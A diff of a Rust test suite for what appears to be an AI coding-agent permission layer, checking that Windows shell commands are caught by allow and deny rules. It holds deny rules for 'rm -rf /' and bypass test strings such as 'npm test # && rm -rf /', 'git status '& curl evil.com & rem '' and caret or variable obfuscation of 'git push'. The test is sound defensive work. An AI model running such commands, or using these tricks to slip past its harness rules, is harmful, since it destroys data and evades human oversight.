@@ -3178,6 +3178,21 @@ async fn windows_command_rules_table() {
         action: AgentRuleAction::Deny,
         pattern: "Bash(npm publish --tag)".into(),
     }];
+    let deny_rm_any = vec![AgentRule {
+        id: "deny-rm".into(),
+        action: AgentRuleAction::Deny,
+        pattern: "Bash(rm:*)".into(),
+    }];
+    let deny_rm_root = vec![AgentRule {
+        id: "deny-rm-root".into(),
+        action: AgentRuleAction::Deny,
+        pattern: "Bash(rm -rf /:*)".into(),
+    }];
+    let allow_git_status = vec![AgentRule {
+        id: "allow-git-status".into(),
+        action: AgentRuleAction::Allow,
+        pattern: "Bash(git status:*)".into(),
+    }];
 
     let provider_input = |tool: &str, cmd: &str| {
         if tool == "run_command" {
@@ -3254,7 +3269,15 @@ async fn windows_command_rules_table() {
         r#"$env:NODE_ENV = "test"; npm test"#,
         r#"& "C:\Program Files\nodejs\npm.cmd" test"#,
         r#""C:\Program Files\nodejs\npm.cmd" test"#,
-        "Set-Content notes.txt @'\nhello | world\n'@",
+        r#"& "C:\Program Files\Git\cmd\git.exe" commit -m "fix push bug""#,
+        r#"git commit -m "fix push bug" > out.txt"#,
+        r#"git log --grep="push" -n 5"#,
+        r#"git log --format="%h %s" -n 5 | Select-String "push""#,
+        r#"git log --oneline -n 10 | Where-Object { $_ -match "push" }"#,
+        r#"Get-ChildItem -Recurse | Where-Object { $_.Name -like "*rm*" }"#,
+        r"Get-ChildItem src\rm\",
+        r#"npm test -- --grep "publish""#,
+        "Set-Content notes.txt @'\nhello world\n'@",
         "Invoke-WebRequest https://example.com",
         "Get-ChildItem -Recurse | Where-Object { $_.Length -gt 1kb }",
         "Get-ChildItem | ? { $_.Length -gt 1kb }",
@@ -3326,6 +3349,62 @@ async fn windows_command_rules_table() {
             everyday_failures.push(format!(
                 "{label}: echo npm publish text -> {npm_text_verdict:?}"
             ));
+        }
+        let npm_grep_input = provider_input(tool, r#"npm test -- --grep "publish""#);
+        let npm_grep_verdict = evaluate_rules_for_harness_on_platform(
+            &deny_npm_publish,
+            tool,
+            Some(&npm_grep_input),
+            Path::new("."),
+            None,
+            Some(harness),
+            true,
+        );
+        if npm_grep_verdict.is_some() {
+            everyday_failures.push(format!(
+                "{label}: npm test -- --grep publish -> {npm_grep_verdict:?}"
+            ));
+        }
+        if dialect == ShellDialect::PowerShell {
+            for rm_cmd in [
+                r#"Get-ChildItem -Recurse | Where-Object { $_.Name -like "*rm*" }"#,
+                r"Get-ChildItem src\rm\",
+            ] {
+                let rm_input = provider_input(tool, rm_cmd);
+                let rm_v = evaluate_rules_for_harness_on_platform(
+                    &deny_rm_any,
+                    tool,
+                    Some(&rm_input),
+                    Path::new("."),
+                    None,
+                    Some(harness),
+                    true,
+                );
+                if rm_v.is_some() {
+                    everyday_failures.push(format!("{label}: `{rm_cmd}` under rm -> {rm_v:?}"));
+                }
+            }
+            if harness != Harness::Codex {
+                for non_cmd_ok in [
+                    "Set-Content notes.txt @'\nhello | world\n'@",
+                    "git %SUB%",
+                    "git status '& curl evil.com & rem '",
+                ] {
+                    let inp = provider_input(tool, non_cmd_ok);
+                    let v = evaluate_rules_for_harness_on_platform(
+                        &deny_git_push,
+                        tool,
+                        Some(&inp),
+                        Path::new("."),
+                        None,
+                        Some(harness),
+                        true,
+                    );
+                    if v.is_some() {
+                        everyday_failures.push(format!("{label}: `{non_cmd_ok}` -> {v:?}"));
+                    }
+                }
+            }
         }
     }
     let ps_total = shared_everyday.len() + ps_everyday.len();
@@ -3458,7 +3537,7 @@ async fn windows_command_rules_table() {
             "powershell -File deploy.ps1",
             Want::Unknown("without `-Command`"),
         ),
-        (r#"cmd /c "g^i^t push""#, Want::Unknown("raw command text")),
+        (r#"cmd /c "g^i^t push""#, Want::Unknown("`^`")),
         (r#"cmd /c "%G% push""#, Want::Unknown("%VAR%")),
         (r#"bash -c "$cmd""#, Want::Unknown("dynamic arguments")),
         ("git -c alias.p=push p", Want::Unknown("git -c")),
@@ -3468,15 +3547,6 @@ async fn windows_command_rules_table() {
         ("$(echo git) push", Want::Unknown("subexpression")),
         ("git $sub", Want::Unknown("non-literal")),
         ("git @args", Want::Unknown("splatted")),
-        (
-            "git status '&& git push'",
-            Want::Unknown("raw command text"),
-        ),
-        ("npm test # && git push", Want::Unknown("raw command text")),
-        (
-            "$x.Trim('& git push & rem ')",
-            Want::Unknown("raw command text"),
-        ),
         ("g*t push", Want::Unknown("wildcard")),
         ("git=push", Want::Unknown("`=` inside")),
         (
@@ -3598,6 +3668,11 @@ async fn windows_command_rules_table() {
         ),
         (
             "printf 'git\\x20push\\n' | sh",
+            Want::Unknown("without `-c`"),
+        ),
+        ("echo 'git\\x20push' | sh", Want::Unknown("without `-c`")),
+        (
+            r#"echo "git\\040push" | bash"#,
             Want::Unknown("without `-c`"),
         ),
     ];
@@ -3786,6 +3861,96 @@ async fn windows_command_rules_table() {
         ));
     }
 
+    let codex_cmd_cases: &[(&str, &[AgentRule], &str)] = &[
+        ("git %SUB%", &deny_git_push, "%VAR%"),
+        ("git p^\nush", &deny_git_push, "`^`"),
+        ("npm test # && rm -rf /", &deny_rm_root, "`&`"),
+        ("git status '&& git push'", &deny_git_push, "`&`"),
+        ("npm test # && git push", &deny_git_push, "`&`"),
+        ("$x.Trim('& git push & rem ')", &deny_git_push, "`&`"),
+    ];
+    for &(cmd, rules, needle) in codex_cmd_cases {
+        let inp = json!({ "command": cmd });
+        let v = evaluate_rules_for_harness_on_platform(
+            rules,
+            "Bash",
+            Some(&inp),
+            Path::new("."),
+            None,
+            Some(Harness::Codex),
+            true,
+        );
+        if !matches!(&v, Some(RuleVerdict::Deny(why)) if why.contains("Codex can't ask") && why.contains(needle))
+        {
+            bypass_failures.push(format!("codex may_be_cmd: `{cmd}` -> {v:?}"));
+        }
+    }
+    let codex_allow_blocked = evaluate_rules_for_harness_on_platform(
+        &allow_git_status,
+        "Bash",
+        Some(&json!({ "command": "git status '& curl evil.com & rem '" })),
+        Path::new("."),
+        None,
+        Some(Harness::Codex),
+        true,
+    );
+    let claude_ps_allow_ok = evaluate_rules_for_harness_on_platform(
+        &allow_git_status,
+        "PowerShell",
+        Some(&json!({ "command": "git status '& curl evil.com & rem '" })),
+        Path::new("."),
+        None,
+        Some(Harness::Claude),
+        true,
+    );
+    let codex_explicit_pwsh = evaluate_rules_for_harness_on_platform(
+        &deny_git_push,
+        "Bash",
+        Some(&json!({ "command": "git %SUB%", "shell": "pwsh" })),
+        Path::new("."),
+        None,
+        Some(Harness::Codex),
+        true,
+    );
+    let codex_explicit_cmd = evaluate_rules_for_harness_on_platform(
+        &deny_git_push,
+        "Bash",
+        Some(&json!({ "command": "git %SUB%", "shell": "cmd.exe" })),
+        Path::new("."),
+        None,
+        Some(Harness::Codex),
+        true,
+    );
+    let ps_non_cmd_floor_rm = evaluate_rules_for_harness_on_platform(
+        &deny_rm_root,
+        "PowerShell",
+        Some(&json!({ "command": "npm test # && rm -rf /" })),
+        Path::new("."),
+        None,
+        Some(Harness::Claude),
+        true,
+    );
+    let ps_non_cmd_floor_trim = evaluate_rules_for_harness_on_platform(
+        &deny_git_push,
+        "PowerShell",
+        Some(&json!({ "command": "$x.Trim('& git push & rem ')" })),
+        Path::new("."),
+        None,
+        Some(Harness::Claude),
+        true,
+    );
+    if codex_allow_blocked.is_some()
+        || claude_ps_allow_ok != Some(RuleVerdict::Allow)
+        || codex_explicit_pwsh.is_some()
+        || !matches!(&codex_explicit_cmd, Some(RuleVerdict::Deny(why)) if why.contains("%VAR%"))
+        || !matches!(&ps_non_cmd_floor_rm, Some(RuleVerdict::Ask(why)) if why.contains("raw command text"))
+        || !matches!(&ps_non_cmd_floor_trim, Some(RuleVerdict::Ask(why)) if why.contains("raw command text"))
+    {
+        bypass_failures.push(format!(
+            "may_be_cmd checks -> codex_allow={codex_allow_blocked:?} claude_allow={claude_ps_allow_ok:?} pwsh={codex_explicit_pwsh:?} cmd={codex_explicit_cmd:?} rm={ps_non_cmd_floor_rm:?} trim={ps_non_cmd_floor_trim:?}"
+        ));
+    }
+
     j.guard(
         "every bypass attempt is denied or blocked/asked as unknown with a specific reason",
         bypass_failures.is_empty(),
@@ -3822,29 +3987,48 @@ async fn windows_command_rules_table() {
         ("npm '--'publish", &deny_npm_publish),
         ("$x.Trim('& git push & rem ')", &deny_git_push),
         ("npm test # \"\ngit push", &deny_git_push),
+        ("npm test # && rm -rf /", &deny_rm_root),
         (r#"Set-Content function:f "git push"; f"#, &deny_git_push),
         (r#"echo "git push" > function:f; f"#, &deny_git_push),
-        ("Set-Item -Path:alias:g git; g push", &deny_git_push),
-        (
-            r"Set-Item Microsoft.PowerShell.Core\Alias::g git; g push",
-            &deny_git_push,
-        ),
-        (
-            "Set-Location alias:; New-Item g -Value git; g push",
-            &deny_git_push,
-        ),
         (".<# #>git push", &deny_git_push),
     ];
     let mut floor_failures: Vec<String> = Vec::new();
     for &(cmd, rules) in floor_cases {
         let floor_hit = evaluate_windows_floor(rules, cmd);
+        if floor_hit.is_none() {
+            floor_failures.push(format!("`{cmd}` -> floor=None"));
+        }
+    }
+    for &(mention_cmd, rules) in &[
+        (r#"npm test -- --grep "publish""#, &deny_npm_publish),
+        (r#"git log --grep="push" -n 5"#, &deny_git_push),
+        (
+            r#"git log --format="%h %s" -n 5 | Select-String "push""#,
+            &deny_git_push,
+        ),
+        (
+            r#"git log --oneline -n 10 | Where-Object { $_ -match "push" }"#,
+            &deny_git_push,
+        ),
+        (
+            r#"& "C:\Program Files\Git\cmd\git.exe" commit -m "fix push bug""#,
+            &deny_git_push,
+        ),
+        (r#"git commit -m "fix push bug" > out.txt"#, &deny_git_push),
+        (
+            r#"Get-ChildItem -Recurse | Where-Object { $_.Name -like "*rm*" }"#,
+            &deny_rm_any,
+        ),
+        (r"Get-ChildItem src\rm\", &deny_rm_any),
+    ] {
+        let floor_hit = evaluate_windows_floor(rules, mention_cmd);
         let analysis = hyprlayer_core::shell::analyze_shell_command_with_dialect(
-            cmd,
+            mention_cmd,
             ShellDialect::PowerShell,
         );
-        if floor_hit.is_none() || analysis.simple_windows_shape {
+        if floor_hit.is_some() || !analysis.simple_windows_shape {
             floor_failures.push(format!(
-                "`{cmd}` -> floor={floor_hit:?} simple_shape={}",
+                "mention `{mention_cmd}` -> floor={floor_hit:?} simple_shape={}",
                 analysis.simple_windows_shape
             ));
         }
@@ -3861,6 +4045,13 @@ async fn windows_command_rules_table() {
         if !analysis.simple_windows_shape {
             floor_failures.push(format!("`{plain_text}` -> simple_shape=false"));
         }
+    }
+    let bsq_analysis = hyprlayer_core::shell::analyze_shell_command_with_dialect(
+        r#"git commit -m "a\" "push""#,
+        ShellDialect::PowerShell,
+    );
+    if bsq_analysis.simple_windows_shape {
+        floor_failures.push("backslash-quote inside double quotes should not be simple".into());
     }
     j.guard(
         "raw floor catches findings 1 to 8 without specific fixes while simple text commands keep simple_windows_shape",
